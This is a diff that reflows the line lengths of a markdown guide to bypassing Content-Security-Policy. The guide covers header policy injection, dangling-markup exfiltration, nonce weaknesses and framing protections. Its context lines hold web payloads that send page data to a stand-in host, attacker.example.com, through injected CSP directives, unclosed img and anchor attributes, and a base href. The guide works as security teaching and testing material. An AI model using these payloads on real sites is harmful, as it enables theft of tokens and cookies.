@@ -2,13 +2,20 @@
 
 ## Overview
 
-CSP bypassed via policy injection when user-controlled input reflected into `Content-Security-Policy` header, allowing attacker to append directives overriding restrictions. When script exec fully blocked, dangling markup enables passive exfil by leveraging unclosed HTML attributes that include subsequent page content in outbound requests. Separate class: `frame-ancestors` vs `X-Frame-Options` behavioral differences leaving pages unprotected in modern browsers.
+CSP bypassed via policy injection when user-controlled input reflected into
+`Content-Security-Policy` header, allowing attacker to append directives
+overriding restrictions. When script exec fully blocked, dangling markup enables
+passive exfil by leveraging unclosed HTML attributes that include subsequent
+page content in outbound requests. Separate class: `frame-ancestors` vs
+`X-Frame-Options` behavioral differences leaving pages unprotected in modern
+browsers.
 
 ## Indicators of Vulnerability
 
 - Query param value (e.g., in `report-uri`) reflected verbatim into CSP header
 - Reflected param not sanitized — semicolons and spaces pass through
-- XSS injection point on page where `img-src` permits requests to external origins
+- XSS injection point on page where `img-src` permits requests to external
+  origins
 - Page uses `X-Frame-Options: ALLOW-FROM` (silently ignored by modern browsers)
 - Inline scripts blocked by `script-src` but no `script-src-elem` explicitly set
 
@@ -48,13 +55,17 @@ Content-Security-Policy: ...; report-uri https://attacker.example.com/report;scr
 <script>alert(document.cookie)</script>
 ```
 
-**Why `script-src-elem` not `script-src`:** Browsers treat first occurrence of same directive as authoritative. `script-src-elem` distinct directive controlling `<script>` elements, *overrides* `script-src` for element-level enforcement in Chrome. **Scope:** Chrome-specific.
+**Why `script-src-elem` not `script-src`:** Browsers treat first occurrence of
+same directive as authoritative. `script-src-elem` distinct directive
+controlling `<script>` elements, *overrides* `script-src` for element-level
+enforcement in Chrome. **Scope:** Chrome-specific.
 
 ---
 
 ## Part 2 — Dangling Markup Attack Against Strict CSP
 
-**Precondition:** XSS injection point exists but CSP blocks all script exec. `img-src` allows external.
+**Precondition:** XSS injection point exists but CSP blocks all script exec.
+`img-src` allows external.
 
 ### Step 1 — Find injection point before sensitive data
 
@@ -79,7 +90,8 @@ Host: attacker.example.com
 <a href='https://attacker.example.com/log?data=
 ```
 
-Chrome blocks requests with raw newlines/angle brackets; anchor-tag variant exempt.
+Chrome blocks requests with raw newlines/angle brackets; anchor-tag variant
+exempt.
 
 ---
 
@@ -106,11 +118,15 @@ Host: attacker.example.com
 
 ## Validation
 
-**CONFIRM (Policy Injection):** Inject benign directive (e.g., `;img-src *`), verify in response header.
+**CONFIRM (Policy Injection):** Inject benign directive (e.g., `;img-src *`),
+verify in response header.
 
-**EXPLOIT (Policy Injection):** Inject `script-src-elem 'unsafe-inline'`, deliver inline XSS.
+**EXPLOIT (Policy Injection):** Inject `script-src-elem 'unsafe-inline'`,
+deliver inline XSS.
 
-**CONFIRM (Dangling Markup):** Inject `<img src='https://attacker.example.com/test?d=`, verify incoming request on attacker server.
+**CONFIRM (Dangling Markup):** Inject `<img
+src='https://attacker.example.com/test?d=`, verify incoming request on attacker
+server.
 
 ---
 
@@ -136,7 +152,8 @@ Content-Security-Policy: script-src 'nonce-r4nd0mV4lu3'
 
 - Nonce predictable or reused
 - Attacker can inject into element carrying valid nonce
-- `base-uri` unrestricted + scripts load via relative paths → `<base href="https://attacker.example.com/">`
+- `base-uri` unrestricted + scripts load via relative paths → `<base
+  href="https://attacker.example.com/">`
 
 ## `frame-ancestors` vs X-Frame-Options
 
@@ -146,7 +163,8 @@ Content-Security-Policy: script-src 'nonce-r4nd0mV4lu3'
 | Multiple origins | Supported | Not supported |
 | `<meta>` delivery | Not supported | Not supported |
 
-**`ALLOW-FROM` silently ignored** by modern browsers. Pages relying on it have **no effective framing restriction**.
+**`ALLOW-FROM` silently ignored** by modern browsers. Pages relying on it have
+**no effective framing restriction**.
 
 ```
 frame-ancestors 'none'
@@ -156,8 +174,12 @@ frame-ancestors 'self' https://trusted.com https://*.partner.com
 
 ## Key Takeaways
 
-- User input reflected into CSP header without sanitization → `script-src-elem 'unsafe-inline'` overrides `script-src` restrictions in Chrome.
-- Dangling markup enables passive exfil (CSRF token theft) without script exec, as long as `img-src` permits external requests.
+- User input reflected into CSP header without sanitization → `script-src-elem
+  'unsafe-inline'` overrides `script-src` restrictions in Chrome.
+- Dangling markup enables passive exfil (CSRF token theft) without script exec,
+  as long as `img-src` permits external requests.
 - `X-Frame-Options: ALLOW-FROM` = no clickjacking protection in modern browsers.
-- `frame-ancestors` must appear in HTTP response header — cannot be delivered via `<meta>`.
-- Nonce-based CSP defeated when static, reused, or `base-uri` unrestricted w/ relative script paths.
+- `frame-ancestors` must appear in HTTP response header — cannot be delivered
+  via `<meta>`.
+- Nonce-based CSP defeated when static, reused, or `base-uri` unrestricted w/
+  relative script paths.
